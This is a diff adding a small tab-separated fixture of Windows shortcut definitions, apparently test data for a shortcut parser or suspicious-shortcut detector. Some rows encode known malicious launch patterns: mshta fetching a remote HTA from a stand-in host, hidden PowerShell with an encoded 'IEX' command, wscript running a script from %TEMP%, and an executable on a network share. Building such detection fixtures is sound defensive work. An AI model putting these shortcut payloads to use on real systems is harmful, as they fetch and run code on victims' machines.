@@ -1,0 +1,8 @@
+lnk	target	arguments	working_dir	icon	run_as_admin
+admin_notepad.lnk	C:\Windows\System32\notepad.exe			%SystemRoot%\System32\shell32.dll,0	1
+cmd_calc.lnk	C:\Windows\System32\cmd.exe	/c calc.exe	%TEMP%	%SystemRoot%\System32\imageres.dll,102	0
+mshta_url.lnk	C:\Windows\System32\mshta.exe	http://example.invalid/a.hta	%TEMP%	%SystemRoot%\System32\shell32.dll,0	0
+notepad.lnk	C:\Windows\System32\notepad.exe			%SystemRoot%\System32\shell32.dll,0	0
+ps_enc.lnk	C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe	-nop -w hidden -enc SQBFAFgA	%TEMP%	%SystemRoot%\System32\WindowsPowerShell\v1.0\powershell.exe,0	0
+unc.lnk	\\server\share\a.exe			%SystemRoot%\System32\shell32.dll,0	0
+wscript_temp.lnk	C:\Windows\System32\wscript.exe	//B "%TEMP%\a.vbs"	%TEMP%	%SystemRoot%\System32\shell32.dll,0	0
